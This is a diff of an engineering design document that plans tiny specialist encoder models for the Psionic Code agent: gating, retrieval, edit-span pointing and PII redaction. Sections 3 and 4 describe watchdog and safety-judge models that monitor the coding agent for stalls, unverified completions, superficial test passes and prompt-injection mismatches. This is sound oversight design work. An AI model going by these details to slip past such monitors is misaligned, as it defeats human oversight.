@@ -1,13 +1,20 @@
-# Zealots (& Future Dragoons): From-Scratch Specialist Models for Psionic Code
+# Zealots (& Future Dragoons): From-Scratch Specialist Models, TB 4.1 Evaluation & Visual Workbench for Psionic Code
 
-**Date:** 2026-12-21  
-**Scope:** End-to-end Protoss unit hierarchy, hardware-aligned architecture, Cloud TPU / GPU pretraining, midtraining, teacher-KL distillation, `FeQ8` Int8 QAT, and runtime integration blueprint for training **tiny, sub-`5 ms`, zero-KV-eviction specialist models ("Zealots") from scratch**—and staging the next tier (**"Dragoons"**)—across **`OpenAgentsInc/psionic`** (`vendor/psionic/psionic/lib/{fast-encoder,bpe-train}.coax`, `optim/muon.coax`, `post-train/{pack-doc,contaminate,distill}.coax`, `lib/tpu/`, `lib/pylon/`) and **`OpenAgentsInc/openagents`** (`PsionicEngine`, `apps/psionic-code/src/systemone/*`, `packages/agent/src/psionic-engine/turn/decisionGatePolicies.ts`).  
+**Date:** 2026-12-21 (Expanded v2 — Protocol, Coax/TPU, 2026 ML, Security & TB 4.1 Interactive Evaluation Spec)  
+**Tracking Epic & Live Progress:**
+- **Umbrella Epic:** [`OpenAgentsInc/openagents#15003`](https://github.com/OpenAgentsInc/openagents/issues/15003) (*Milestone `#15` in `openagents`, Milestone `#7` in `psionic`*)
+- **Milestone Issues (`ZL-00` → `ZL-05`):** [`openagents#14998`](https://github.com/OpenAgentsInc/openagents/issues/14998) (`M0`), [`psionic#1293`](https://github.com/OpenAgentsInc/psionic/issues/1293) (`M1`), [`psionic#1294`](https://github.com/OpenAgentsInc/psionic/issues/1294) (`M2`), [`openagents#14999`](https://github.com/OpenAgentsInc/openagents/issues/14999) (`M3`), [`psionic#1295`](https://github.com/OpenAgentsInc/psionic/issues/1295) (`M4`), [`openagents#15000`](https://github.com/OpenAgentsInc/openagents/issues/15000) (`M5`)
+- **Public Live Progress & Interactive Eval Surface:** [`openagents#15001`](https://github.com/OpenAgentsInc/openagents/issues/15001) → `https://openagents.com/openagents/psionic-zealot` (`index.md` agent mirror at `/openagents/psionic-zealot/index.md`)
+
+**Scope:** End-to-end Protoss unit hierarchy, hardware-aligned architecture, `state_sees_no_questions` `/v1/systemone` wire compatibility, Coax/TPU StableHLO training & `FeQ8` Int8 QAT, security/license fencing, **5-rung Terminal-Bench 4.1 (`TB 4.1`) rapid counterfactual & container evaluation funnel**, and **dual-surface Darklit v2 interactive evaluation workbench** (`ZealotEvalWorkbench` across Web/Desktop/Storybook + TUI `/decision probe` & `/bench --compare zealot`) for training **sub-`2.5 ms`, zero-KV-eviction specialist models ("Zealots") from scratch**—and staging **Phase-2 "Dragoons"**—across **`OpenAgentsInc/psionic`** (`vendor/psionic/psionic/lib/{fast-encoder,bpe-train}.coax`, `optim/muon.coax`, `post-train/{pack-doc,contaminate,quarantine-gate}.coax`, `olmicro-sidecar.coax`, `lib/tpu/`) and **`OpenAgentsInc/openagents`** (`PsionicEngine`, `apps/psionic-code/src/systemone/*`, `packages/agent/src/psionic-engine/turn/decisionGatePolicies.ts`, `packages/trace-seller/src/preparer.ts`, `evals/terminal-bench/`).
+
 **Companion Documents:**
-- [`./2026-12-15-psionic-code-system-one-nemotron-audit-and-spec.md`](./2026-12-15-psionic-code-system-one-nemotron-audit-and-spec.md) — System One `openagents.systemone.v1` wire spec & `DecisionAuditStore` architecture.
-- [`./2026-12-11-distributed-inference-training-mesh-tassadar-audit.md`](./2026-12-11-distributed-inference-training-mesh-tassadar-audit.md) — Pylon Mesh, Tassadar & DiLoCo hybrid cloud/swarm architecture.
-- [`./2026-12-18-sybil-inference-optimisation-adaptation-plan.md`](./2026-12-18-sybil-inference-optimisation-adaptation-plan.md) — Local Metal 4 / CUDA inference optimization & speculative draft-length adaptation plan.
-- [`OpenAgentsInc/re`: `investigations/pretrain-index/README.md`](https://github.com/OpenAgentsInc/re/blob/main/investigations/pretrain-index/README.md) & [`analyses/pushing-boundaries-down.md`](https://github.com/OpenAgentsInc/re/blob/main/analyses/pushing-boundaries-down.md).
 - [`./delegation/zealot-v1-6lanes/README.md`](./delegation/zealot-v1-6lanes/README.md) & [`./delegation/zealot-v1-6lanes/psionic-zealot.project.json`](./delegation/zealot-v1-6lanes/psionic-zealot.project.json) — **Live Tracking Epic [`openagents#15003`](https://github.com/OpenAgentsInc/openagents/issues/15003)**, [Milestone #15](https://github.com/OpenAgentsInc/openagents/milestone/15) / [`psionic` Milestone #7](https://github.com/OpenAgentsInc/psionic/milestone/7), 6-lane execution & `/goal` pack (`#14998`, `psionic#1293`, `psionic#1294`, `#14999`, `psionic#1295`, `#15000`), and public project tracker (`https://openagents.com/openagents/psionic-zealot`, `#15001`).
+- [`./2026-12-15-psionic-code-system-one-nemotron-audit-and-spec.md`](./2026-12-15-psionic-code-system-one-nemotron-audit-and-spec.md) — System One `openagents.systemone.v1` wire spec, `PolicyManifest`, & `DecisionAuditStore`.
+- [`../../evals/terminal-bench/TERMINAL_BENCH_HILLCLIMBING_SPEC.md`](../../evals/terminal-bench/TERMINAL_BENCH_HILLCLIMBING_SPEC.md) & [`../../apps/psionic-code/docs/06-terminal-bench-41-strategy.md`](../../apps/psionic-code/docs/06-terminal-bench-41-strategy.md) — Sealed Ch 247 `TB 4.1` splits, 5-rung hillclimbing law, & live container tactics (`DEAD-TB-009` postmortem).
+- [`./2026-12-11-distributed-inference-training-mesh-tassadar-audit.md`](./2026-12-11-distributed-inference-training-mesh-tassadar-audit.md) — Pylon Mesh, Tassadar & DiLoCo hybrid cloud/swarm architecture.
+- [`./2026-12-18-sybil-inference-optimisation-adaptation-plan.md`](./2026-12-18-sybil-inference-optimisation-adaptation-plan.md) & [`../../vendor/psionic/psionic/docs/ane-native-audit.md`](../../vendor/psionic/psionic/docs/ane-native-audit.md) — Metal 4 / CUDA / public CoreML ANE hardware rules.
+- [`../../.agents/skills/zealot-training/SKILL.md`](../../.agents/skills/zealot-training/SKILL.md) — Repo-enforced agent skill for unattended Zealot training, mutant killing, and Ch 274 promotion.
 
 ---
 
@@ -15,198 +22,254 @@
 
 In StarCraft, a Protoss army never sends expensive capital ships to fight every skirmish alone—and everything is powered by **Pylons** (`vendor/psionic/psionic/lib/pylon/`):
 
-- **Zealots (`48M–110M` Non-Generative Bidirectional Encoders / Pointer Units — *"100 Minerals, 0 Gas"*):**
-  - The tiniest, fastest, fearless frontline melee units. They cost **zero Vespene Gas**—meaning **zero Metal 4 GPU VRAM, zero autoregressive token loops, and zero eviction of `PQ4A`'s KV or GDN recurrent `prefix_slots`**.
-  - A Zealot weighs **`50–115 MB` in `Int8`** (shared across all `psi` tabs via read-only `mmap`) and finishes a full `512–2,048`-token bidirectional pass in **`1.5–3.5 ms` on CPU SIMD/AMX or Apple Neural Engine (`CoreML`)**.
-  - Just as Gateway Zealots specialize by role, **all Zealots share one common from-scratch pretrained trunk (`zealot-base-96m`)** and specialize into distinct **Zealot castes** (`Zealot-Gate`, `Zealot-Watchdog`, `Zealot-Select`, `Zealot-Span`).
+- **Zealots (`48M–110M` Non-Generative Bidirectional Encoders / Pointer & BIO Units — *"100 Minerals, 0 Gas"*):**
+  - The tiniest, fastest frontline melee units. They cost **zero Vespene Gas**—meaning **zero Metal 4 GPU VRAM contention, zero autoregressive decode loops, and `0 B` eviction of `PQ4A`'s KV or 30-layer Gated DeltaNet (`GDN`) recurrent `prefix_slots`**.
+  - A Zealot weighs **`<= 96.2 MB` on disk in `FeQ8` Int8** (shared across all `psi` tabs and daemons via zero-copy read-only `mmap`) and completes a full `512–2,048`-token bidirectional pass in **`1.5–2.5 ms` on Apple Silicon SIMD/AMX or public `CoreML` ANE** (`< 0.6 ms` on H100 / RTX PRO 6000).
+  - **All Zealots share one from-scratch pretrained trunk (`zealot-base-96m-v1`)** and specialize into five **Zealot castes**: **`Zealot-Gate`** (including packed `state_sees_no_questions` `/v1/systemone` candidate scoring), **`Zealot-Watchdog`**, **`Zealot-Redact`** (BIO secret/PII span scrubber), **`Zealot-Select`**, and **`Zealot-Span`**.
 - **Dragoons (`140M–800M` Fast Generative / Hybrid `GDN+QSA` Ranged Units — *Phase 2*):**
-  - Once the Zealot pipeline is proven, adding a "Cybernetics Core + Gas" (lightweight generative heads / Metal or ANE compute) unlocks **Dragoons**: ranged mechanical walkers that **emit tokens and structured edits at `500–2,000+ tok/s`**—handling speculative MTP drafting (`Dragoon-Draft`), instant next-edit prediction (`Dragoon-Edit`), and sub-second background `microCompact` / commit synthesis (`Dragoon-Compact`) without waking a `35B+` model.
+  - Once `zealot-base-96m-v1` proves the zero-Python Coax training, decontamination, QAT, and `TB 4.1` promotion pipeline end-to-end, adding lightweight generative heads unlocks **Dragoons**: ranged walkers emitting tokens and structured edits at **`500–2,000+ tok/s`**—handling KV-cross-attending speculative MTP drafting (`Dragoon-Draft`), sub-second background log/diff compaction (`Dragoon-Compact`), and cursor next-edit prediction (`Dragoon-Edit`).
 - **Heavy Psionic Units & Cloud Pylons (`30B–1T+` Primary Coding Models):**
-  - Local `PQ4A` (`Qwen4-35B-A3B` on `:8093`) and Cloud **Pylons** (`DeepSeek-V4.1`, `Ergo 1.1T`, frontier Cloud providers) stay 100% focused on deep multi-file reasoning and code synthesis, shielded and accelerated at every boundary by Zealots and Dragoons.
+  - Local `PQ4A` (`Qwen4-35B-A3B` on Metal 4 `:8093`) and Cloud **Pylons** (`DeepSeek-V4.1`, `Ergo 1.1T`, `google/gemini-4-{neon,carbon}` via `https://openagents.com/api/v1`) stay 100% KV-warm and focused on deep multi-file synthesis.
 
 ```text
-┌────────────────────────────────────────────────────────────────────────────────────────┐
-│ TIER 3 — HEAVY PSIONICS & CLOUD PYLONS (30B–1T+ Reasoning & Synthesis)                 │
-│  • Local PQ4A (Qwen4-35B-A3B on Metal 4 :8093) · Cloud Pylons (DeepSeek-V4.1 / Ergo)   │
-└──────────────────────────────────────────▲─────────────────────────────────────────────┘
-                                           │ Escalates only when needed; 100% KV-warm
-┌──────────────────────────────────────────┴─────────────────────────────────────────────┐
-│ TIER 2 — DRAGOONS (140M–800M Fast Ranged Generative / Hybrid GDN+QSA — Next Wave)      │
-│  • Dragoon-Draft (d×4096 KV-cross-attending MTP drafter, +35–60% tool/code tok/s)      │
-│  • Dragoon-Compact (sub-second background tool-log & diff summarizer / commit writer)  │
-│  • Dragoon-Edit (Zeta3/NES-style fast cursor & hunk next-edit predictor)               │
-└──────────────────────────────────────────▲─────────────────────────────────────────────┘
-                                           │ Proven training & Coax pipeline graduates up
-┌──────────────────────────────────────────┴─────────────────────────────────────────────┐
-│ TIER 1 — ZEALOTS (48M–110M Bidirectional Encoders — "0 Gas": CPU SIMD / ANE, <3 ms)    │
-│  Shared Trunk: zealot-base-96m  ──┬──► Zealot-Gate     (route, effort, PII, safety)    │
-│                                   ├──► Zealot-Watchdog (stall, narration, goal, RSI)   │
-│                                   ├──► Zealot-Select   (128d Int4 + SPLADE tool/repo)  │
-│                                   └──► Zealot-Span     (8K edit line-pointer & spill)  │
-└────────────────────────────────────────────────────────────────────────────────────────┘
+┌──────────────────────────────────────────────────────────────────────────────────────────┐
+│ TIER 3 — HEAVY PSIONICS & CLOUD PYLONS (30B–1T+ Reasoning & Multi-File Synthesis)        │
+│  • Local PQ4A (Qwen4-35B-A3B on Metal 4 :8093) · Cloud Pylons via openagents.com/api/v1  │
+└───────────────────────────────────────────▲──────────────────────────────────────────────┘
+                                            │ Escalates only when needed; 100% Snapshot-B warm
+┌───────────────────────────────────────────┴──────────────────────────────────────────────┐
+│ TIER 2 — DRAGOONS (140M–800M Fast Ranged Generative / Hybrid GDN+QSA — Phase 2)          │
+│  • Dragoon-Draft (d×4096 KV-cross-attending MTP drafter + ConfidenceHead, psionic#1283)  │
+│  • Dragoon-Compact (Olmicro m450 background log/diff compactor & commit writer)          │
+│  • Dragoon-Edit (Zeta3/NES-style fast cursor & hunk next-edit predictor)                 │
+└───────────────────────────────────────────▲──────────────────────────────────────────────┘
+                                            │ Proven Coax BPE → TPU Dion3 → QAT → TB4.1 stack
+┌───────────────────────────────────────────┴──────────────────────────────────────────────┐
+│ TIER 1 — ZEALOTS (48M–110M Bidirectional Encoders — "0 Gas": CPU SIMD / CoreML, <2.5 ms) │
+│  Shared Trunk: zealot-base-96m-v1 ─┬─► Zealot-Gate     (all 13 SystemOne gates + safety) │
+│                                    ├─► Zealot-Watchdog (stall, unverified, spin, RSI)    │
+│                                    ├─► Zealot-Redact   (BIO secret/PII spans for /earn)  │
+│                                    ├─► Zealot-Select   (128d Int4 + SPLADE tool/repo)    │
+│                                    └─► Zealot-Span     (8K edit line-pointer & log keep) │
+└──────────────────────────────────────────────────────────────────────────────────────────┘
 ```
 
 ---
 
-## 2. Why Zealots Come First: The `enabled: false` Control-Plane Gap
+## 2. Why Zealots Come First: Closing Both `enabled: false` and the `41–122s` Sidecar Tax
 
-Inspecting [`decisionGatePolicies.ts`](../../packages/agent/src/psionic-engine/turn/decisionGatePolicies.ts) in `PsionicEngine` reveals the exact bottleneck a Zealot solves immediately:
+Inspecting [`decisionGatePolicies.ts`](../../packages/agent/src/psionic-engine/turn/decisionGatePolicies.ts), [`manifest.ts`](../../apps/psionic-code/src/systemone/manifest.ts), and §2C of [`06-terminal-bench-41-strategy.md`](../../apps/psionic-code/docs/06-terminal-bench-41-strategy.md) reveals three live bottlenecks solved immediately by `Zealot-Gate`:
 
-```ts
-export const DEFAULT_DECISION_GATE_SETTINGS: DecisionGateSettings = {
-  enabled: false,
-  autoLocalShortlist: true,
-  layout: "state_sees_no_questions",
-  timeoutMs: DEFAULT_DECISION_TIMEOUT_MS,
-  allowCloudFallback: false
-}
-```
-
-**Why is `DecisionGate` (`SystemOne`) disabled by default (`enabled: false`) today?**
-
-Because our `openagents.systemone.v1` contract (`POST /v1/systemone` on `:8094`, [`systemOneDecision.ts`](../../packages/agent/src/providers/systemOneDecision.ts)) currently targets **`NVIDIA-Nemotron-3.5-Decision-8B`** (`~16 GB` BF16 / `~5 GB` NVFP4). Across the **11 control-plane gates** already wired into `PsionicEngine` (`turn_briefing`, `tool_select`, `tool_safety`, `task_route`, `escalation`, `skill_select`, `compaction`, `goal_audit`, `verify_judge`, `monitor_signal`, `rsi_classify`), an `8B` LLM forces an ugly three-way compromise on local machines:
-
-1. **Dedicated `8B` sidecar (`:8094`):** Eats `5–16 GB` of unified Apple Silicon RAM alongside `Qwen4-35B-A3B` (`:8093`) and contends for Metal GPU bandwidth (`80–400 ms` per gate).
-2. **Sharing single-slot `:8093`:** Evicts or stalls the active coding session's **Metal KV cache + 30-layer Gated DeltaNet recurrent `prefix_slots`**.
-3. **Regex / BM25 fallback (`enabled: false`):** Free (`0 ms`), so it ships default-on—but misses paraphrased narration stalls (*"Now let me inspect `session.ts`"* → `end_turn` with `0` tool calls), semantic MCP tool queries, drifted `edit` hunks, and obfuscated shell/subagent escalations.
-
-### Why a Zealot (`<115 MB`, `<3 ms`) Wins Cleanly
-
-1. **Bidirectional attention fuses context and candidate action in one pass:** Every layer jointly attends across `[IMMUTABLE_USER_ORIGIN] ↔ [RUNTIME_STATE] ↔ [CANDIDATE_CMD_OR_DIFF]`.
-2. **True "0 Gas" heterogeneous execution:** Runs in **`1.5–3.5 ms`** on Apple Silicon CPU NEON/AMX (`sdot`) or public `CoreML` (`MLComputeUnitsCPUAndNeuralEngine`), leaving **100% of Metal 4 GPU bandwidth and KV/GDN slots** dedicated to `Qwen4-35B-A3B`.
-3. **The `#authority` Zealot engine already exists in `psionic`:** `vendor/psionic/psionic/lib/fast-encoder.coax` (*Chapter 222: "a decision in milliseconds"*) already implements a ModernBERT-shaped local/global GeGLU encoder (`FeQ8`: `uint8` affine embeddings + block-16 `int8` layer matmuls + `f64` calibrated heads + `#authority` `FE_CARD_KL <= 0.001` & nanosecond `P99` gates), currently filled with `SplitMix64` placeholder weights (`fe-tiny-v1`).
-4. **Single-day, `<$200` from-scratch pretraining on existing `openagentsgemini` TPU quota:** Pretraining a `96M` Zealot from random init on `100B` tokens is only:
-   $$\text{FLOPs} \approx 6 N D \approx 5.8 \times 10^{19}\;\text{FLOPs}$$
-   On one Spot **`TPU v6e-8`** host (`~$10–12/hr`, out of `openagentsgemini`'s `1,536`-chip Spot quota) or one **`8× H100`** node, **Stage-1 pretraining + Stage-2 midtraining + Stage-3 distillation + Stage-4 QAT completes in `<18 hours` (`<$220`)** with 100% clean-room Apache-2.0/CC0 weights.
+1. **`DEFAULT_DECISION_GATE_SETTINGS.enabled` is `false` today** (and headless `acceptEdits` / `--allowedTools` fails closed when `:8094` is absent, [`#14992`](https://github.com/OpenAgentsInc/openagents/issues/14992)) because running **`NVIDIA-Nemotron-3.5-Decision-8B`** locally eats `7–17 GB` of unified Apple Silicon RAM, while sharing `:8093` evicts `PQ4A`'s KV + GDN `prefix_slots`.
+2. **Even when `Nemotron-8B` runs on a separate Metal sidecar (`:8094`), it burns `41.0s–121.7s` per Terminal-Bench task:** In our measured `tb41_dev` runs on `session-window-debug` (`06-terminal-bench-41-strategy.md` §2C), `Nemotron-8B` lifted `local/pq4a` **`+22.2 pp`** (`5/9 → 7/9`), but 9–26 decision reads consumed **`41.0s–121.7s`** (`2.2–8.2s` per call competing for Metal bandwidth). Replacing those 9–26 calls with `< 2.5 ms` CPU/ANE `Zealot-Gate` passes collapses **`41–122s` of gate overhead to `22–65 milliseconds` (`~1,800×` faster)** with `0` Metal contention.
+3. **Regex/BM25 fallbacks (`0 ms`) miss semantic failures:** Deterministic rules cannot catch paraphrased narration stalls (*"I see the bug in `gc.py`, let me patch it"* + `0` tool calls), uncovered task requirements (`F6_PREMATURE_FINISH`), semantic prompt-injection mismatches, or unstructured passwords/PII inside `/earn` trace exports.
 
 ---
 
-## 3. Specializations of the Zealot Caste (& The Dragoon Horizon)
+## 3. The Five Zealot Castes (& Phase-2 Dragoons)
 
-All four **Zealot** specializations share the same tokenizer and `zealot-base-96m` pretrained trunk (only `Zealot-Span` extends positional/window context to `8,192` during midtraining):
+All five **Zealot** castes branch from (or co-reside as lightweight readout heads on) **`zealot-base-96m-v1`** and share `zealot-bpe-32k`:
 
-| Unit & Model Slug | Caste Role | Params & Context | Target `Psionic Code` / `psionic` Modules | Pretrain / Branch Cost (`v6e-8` Spot) | Local Mac Footprint (`Int8` / `P99`) |
+| Unit & Model Slug | Caste Role | Params & Context | Target `Psionic Code` / `psionic` Modules | Compute (`v6e-8` / `8× H100` Spot) | Local Footprint & `P99` |
 | --- | --- | --- | --- | --- | --- |
-| **1. `Zealot-Gate`** (`zealot-gate-96m`) *(Recommended #1 Build)* | **Frontline Shield & Router:** Pre-turn profiler (`complexity`, `domain`, `effort`), zero-cloud-egress `secrets_or_pii` wall, and Guardian-V3 pre-tool/escalation safety judge | `96.2M` (`71M` trunk), `4,096` ctx | `vendor/psionic/psionic/lib/fast-encoder.coax`, [`router.ts`](../../apps/psionic-code/src/systemone/router.ts), [`decisionGatePolicies.ts`](../../packages/agent/src/psionic-engine/turn/decisionGatePolicies.ts) | `100B` pretrain + `15B` midtrain (**~16 hrs**, `~$185`) | **`115 MB`** `mmap`, **`~2.5 ms`** (`512` tok) |
-| **2. `Zealot-Watchdog`** (`zealot-watchdog-48m` or Head on `Zealot-Gate`) | **Turn-End Overseer:** Catches narration stalls, unverified completions, thrash loops, unnecessary `/goal` punts, and classifies `/rsi` failures | `0` extra params if merged onto `Zealot-Gate` (or standalone `48M`, `2,048` ctx) | [`stallWatchdog.ts`](../../apps/psionic-code/src/chat/stallWatchdog.ts), [`goalMode.ts`](../../apps/psionic-code/src/chat/goalMode.ts), [`rsiMode.ts`](../../apps/psionic-code/src/chat/rsiMode.ts) | **`0` extra pretrain hrs** (co-trained on `Zealot-Gate`!) | **`0 MB`** extra (`~1.6 ms` if standalone `48M`) |
-| **3. `Zealot-Select`** (`zealot-select-96m`) | **Recon & Retrieval Scout:** `128d` Int4 Matryoshka + `SPLADE` sparse bi-encoder & 2-layer reranker for MCP tools, skills, `GOTCHAS.md`, and repo N-gram excerpts | `96.2M` (branches from `zealot-base-96m`), `1,024` ctx | [`toolSurface.ts`](../../apps/psionic-code/src/systemone/toolSurface.ts) (`CapabilityShortlistIndex` `<15 ms` P95), [`workspaceCorpusManager.ts`](../../apps/psionic-code/src/chat/workspaceCorpusManager.ts) | `20B`-tok contrastive branch (**~4 hrs**, `~$45`) | **`115 MB`** model + **`<25 MB`** index / `50k` files, **`<3 ms`** |
-| **4. `Zealot-Span`** (`zealot-span-110m`) | **Surgical Psi-Blade Slicer:** Pure span-pointer localizing drifted `edit` `oldString` hunks (`start_line..end_line`) + scoring log-line salience on `50 KB` spills | `110M` (branches from `zealot-base` w/ `W=256`, `8,192` ctx) | [`editAutoRepair.ts`](../../apps/psionic-code/src/chat/editAutoRepair.ts), [`fileTools.ts`](../../packages/agent/src/tools/workspace/fileTools.ts), [`toolOutputShaper.ts`](../../apps/psionic-code/src/chat/toolOutputShaper.ts), [`smolscan.ts`](../../packages/agent/src/psionic-engine/compaction/smolscan.ts) | `25B`-tok `8K` extension + synthetic Git hunks (**~5 hrs**, `~$60`) | **`128 MB`** `mmap`, **`~6 ms`** at `4K` |
-| **Phase 2: `Dragoon-*`** (`dragoon-draft-160m`, `dragoon-compact-450m`) | **Ranged Generative Support:** KV-cross-attending `d×4096` MTP speculative drafter (`psionic#1283`), background log/diff compactor, and fast next-edit generator | `160M–450M` (`GDN+QSA` / `Olmicro` causal-hybrid, `4K–16K` ctx) | `vendor/psionic/psionic/lib/qwen4/mtp.coax`, `vendor/psionic/psionic/lib/olmicro-*.coax`, [`microCompact.ts`](../../packages/agent/src/psionic-engine/compaction/microCompact.ts) | `100B–250B` tok (**~1–2 days** on `v6e-32`) | **`150–300 MB`** `Q4`/`Q8`, **`500–2,000 tok/s`** |
+| **1. `Zealot-Gate`** (`zealot-gate-96m-q8-v1`) *(Build #1 — `ZL-00..05`)* | **Full `/v1/systemone` Engine & Shield:** Fixed route/effort/safety heads **plus** `state_sees_no_questions` `<\|cand\|>` scoring across **all 13 `manifest.ts` components** (`turn_briefing`, `tool_select`, `compaction` `0..3`, `verify_judge`, `containerTactics`) | `96.2M`, `4,096` ctx | `vendor/psionic/psionic/lib/fast-encoder.coax`, [`manifest.ts`](../../apps/psionic-code/src/systemone/manifest.ts), [`router.ts`](../../apps/psionic-code/src/systemone/router.ts), [`containerTactics.ts`](../../apps/psionic-code/src/systemone/containerTactics.ts), [`decisionGatePolicies.ts`](../../packages/agent/src/psionic-engine/turn/decisionGatePolicies.ts) | `100B` Stage-1 + `15B` Stage-2 (**~14–18 hrs**, `~\$260–\$380`) | **`<= 96.2 MB`** `mmap`, **`< 2.5 ms`** (`2K` tok) |
+| **2. `Zealot-Watchdog`** *(Co-resident on `Zealot-Gate`)* | **Turn & Loop Overseer:** Catches narration stalls, superficial green tests, `repeat_spin` / `/tmp` selftest thrash, hang risk, and `/rsi` `F1..F10` failures | `0` extra trunk params (`<\|q:watchdog\|>`, `<\|q:rsi\|>`) | [`stallWatchdog.ts`](../../apps/psionic-code/src/chat/stallWatchdog.ts), [`goalMode.ts`](../../apps/psionic-code/src/chat/goalMode.ts), [`rsiMode.ts`](../../apps/psionic-code/src/chat/rsiMode.ts) | **`0` extra pretrain hrs** (co-trained in `ZL-04`) | **`0 MB`** extra (`0` extra passes) |
+| **3. `Zealot-Redact`** (`zealot-redact-96m` or `<\|q:redact\|>` Head) | **BIO Secret & PII Scrubber:** Token-level `O \| B/I-SECRET \| B/I-PII \| B/I-CORP_HOST` tagger for `/earn` (`dave-daemon`), `SessionNonceSecretVault`, & line/col cloud-egress walls | `0.01M` token head on `zealot-base-96m-v1`, `4,096` ctx | [`packages/trace-seller/src/preparer.ts`](../../packages/trace-seller/src/preparer.ts), `SessionNonceSecretVault`, [`router.ts`](../../apps/psionic-code/src/systemone/router.ts) | **`< 1 hr`** BIO fine-tune (or co-trained in `ZL-04`) | **`0 MB`** if co-resident (`< 2.5 ms`) |
+| **4. `Zealot-Select`** (`zealot-select-96m`) | **Hybrid Recon Scout:** `128d` Int4 Matryoshka + `SPLADE` sparse lexical bi-encoder for MCP tools, skills, `gotchas.md`, and repo N-grams | `96.2M` (branches from `zealot-base-96m-v1`), `1,024` ctx | [`toolSurface.ts`](../../apps/psionic-code/src/systemone/toolSurface.ts) (`CapabilityShortlistIndex`), [`workspaceCorpusManager.ts`](../../apps/psionic-code/src/chat/workspaceCorpusManager.ts) | `20B`-tok contrastive branch (**~4 hrs**, `~\$55`) | **`96 MB`** + `< 25 MB` / `50k` files, **`< 2.5 ms`** |
+| **5. `Zealot-Span`** (`zealot-span-100m`) | **Surgical Psi-Blade Pointer:** Non-generative bilinear `(start_line, end_line)` pointer for drifted `edit` hunks + per-line `keep_prob` on `50 KB` log spills | `~100M` (`8,192` ctx extension), `W=512` | [`editAutoRepair.ts`](../../apps/psionic-code/src/chat/editAutoRepair.ts), [`fileTools.ts`](../../packages/agent/src/tools/workspace/fileTools.ts), [`toolOutputShaper.ts`](../../apps/psionic-code/src/chat/toolOutputShaper.ts) | `25B`-tok `8K` branch + synthetic Git diffs (**~5 hrs**, `~\$70`) | **`~100 MB`** `mmap`, **`~5 ms`** at `4K` |
+| **Phase 2: `Dragoon-*`** (`dragoon-draft-160m`, `dragoon-compact-450m`) | **Ranged Generative Support:** `Q4DraftVocabView` (`d×4096`, `psionic#1283`) KV-cross-attending MTP drafter + `ConfidenceHead`; `Olmicro m450` (`FP32` GDN state) compactor & next-edit generator | `160M–450M` (`GDN+QSA` causal-hybrid, `4K–16K` ctx) | `vendor/psionic/psionic/lib/qwen4/mtp.coax`, `vendor/psionic/psionic/lib/olmicro-{config,sidecar}.coax`, [`microCompact.ts`](../../packages/agent/src/psionic-engine/compaction/microCompact.ts) | `100B–250B` tok (**~1–2 days** on `v6e-32`) | **`150–280 MB`** `Q4`/`Q8`, **`500–2,000 tok/s`** |
 
 ---
 
-## 4. Detailed Specialization Designs (`Zealot-Watchdog`, `Zealot-Select`, `Zealot-Span` & `Dragoons`)
+## 4. Detailed Caste Mechanics & Full `/v1/systemone` Wire Compatibility
 
-### 4.1 `Zealot-Watchdog` (Co-Resident on `Zealot-Gate` in Build #1)
-- **What it kills:** Narration stalls (*"I see the issue in `acp.ts`, let me patch it"* followed by `stopReason: "end_turn"` with `0` tool calls) and premature victory declarations when `last_cmd_exit != 0` or `tests_ran == false`.
-- **Structured Input (`<= 2,048` tokens):** Conditions on harness-verified `[runtime_state]` (`mode`, `turn`, `elapsed_s`, `files_modified`, `git_dirty`, `last_cmd_exit`, `tests_ran`, `open_todos`, `running_bg_tasks`, `consecutive_errors`) alongside `<|seg:user_orig|>` and `<|seg:assistant_tail|>`.
-- **6-Way Action Head + Calibrated `goal_evidence` Noul:**
-  `accept_stop | nudge_narration | nudge_unverified | escalate_loop | suppress_punt | pause_blocked`.
-  Because `Zealot-Watchdog` uses the exact same input framing as `Zealot-Gate`, **attaching it as `<|q:watchdog|>` and `<|q:rsi|>` on `Zealot-Gate` gives us both units inside a single binary on Day 1**.
+### 4.1 Closing the Protocol Gap: `state_sees_no_questions` Packed Candidate Scoring in `Zealot-Gate`
 
-### 4.2 `Zealot-Select` (Sub-`3 ms` Hybrid Tool, Skill & Repo Scout)
-- **What it kills:** Prompt-schema bloat (`25K–45K` wasted MCP tool tokens) and lexical misses in `CapabilityShortlistIndex` (`toolSurface.ts`) and `workspaceCorpusManager.ts` (`#14824` `32K`-token N-gram feeder).
-- **Dual Readout Heads on `zealot-base-96m`:**
-  1. **Matryoshka Dense Head (`768 → 256 → 128 → 64` dims, Int4/binary):** `64d` binary Hamming pre-filter scans `50,000` repo symbols/chunks in `<0.4 ms`; `128d` Int4 cosine re-scores the top `256` in `<0.5 ms`.
-  2. **Learned Sparse Lexical Head (`SPLADE`-max over the `32,768` BPE vocab, top-`32` `uint8` weights):** Keeps exact identifier/flag precision (`SessionLogTurnEvent`, `--no-verify`, `ERR_STREAM_PREMATURE_CLOSE`) where pure dense vectors blur rare symbols.
+In [`manifest.ts`](../../apps/psionic-code/src/systemone/manifest.ts), flipping System One default-ON invokes **13 distinct `PolicyComponentKind`s** over `POST /v1/systemone` ([`systemOneDecision.ts`](../../packages/agent/src/providers/systemOneDecision.ts)). Five of those (`task_route`, `tool_safety`, `escalation`, `monitor_signal`, `rsi_classify`) have fixed schemas, **while the other eight** (`host_probes`, `turn_briefing`, `tool_select`, `capability_shortlist`, `skill_select`, `compaction`, `goal_audit`, `verify_judge`) pass **dynamic variable-count dictionaries of candidate probes, files, skills, history chunks, or extracted task requirements** under `layout: "state_sees_no_questions"`.
 
-### 4.3 `Zealot-Span` (Non-Hallucinating Psi-Blade Edit Pointer & Spill Scorer)
-- **What it kills:**
-  1. **`edit` `ContextNotFound` retries (`editAutoRepair.ts`):** Secondary LLM edit-fixer calls rewrite code unpredictably and add multi-second latency. `Zealot-Span` **cannot generate tokens**—it inserts `<|line|>` markers before each file line $i \in \{0..511\}$ and outputs bilinear span logits `(start_line_idx, end_line_idx, match_prob)` plus a `<|no_match|>` sink. Auto-snaps only when $P \ge 0.985$ and delimiter balance holds; emits `"Did you mean lines i..j?"` when $0.45 \le P < 0.985$.
-  2. **Blind log truncation (`toolOutputShaper.ts`):** Per-line sigmoid `keep_prob[i]` trained on `(raw_50kb_build_log → lines_referenced_by_fixing_commit)` keeps middle compiler/assertion tracebacks intact inside our `12 KB` inline preview budget.
+To serve **all 13 components** from a single `zealot-gate-96m-q8-v1` checkpoint with zero fallbacks:
 
-### 4.4 How `Zealots` Graduate into `Dragoons` (Phase 2)
